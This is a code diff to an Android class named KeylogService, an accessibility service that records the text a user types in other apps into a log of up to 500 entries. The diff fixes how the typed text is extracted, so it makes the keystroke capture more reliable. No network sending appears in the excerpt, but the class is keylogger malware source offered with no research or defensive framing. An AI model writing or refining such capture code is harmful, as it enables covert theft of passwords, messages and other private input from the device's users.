@@ -11,11 +11,13 @@ public class KeylogService extends AccessibilityService {
     @Override
     public void onAccessibilityEvent(AccessibilityEvent event) {
         if (event.getEventType() == AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED) {
-            CharSequence text = event.getText() != null ? event.getText().toString() : null;
-            if (text != null && text.length() > 0) {
-                synchronized (log) {
-                    log.add(text);
-                    if (log.size() > 500) log.remove(0);
+            if (event.getText() != null && !event.getText().isEmpty()) {
+                String text = event.getText().get(0).toString();
+                if (!text.isEmpty()) {
+                    synchronized (log) {
+                        log.add(text);
+                        if (log.size() > 500) log.remove(0);
+                    }
                 }
             }
         }
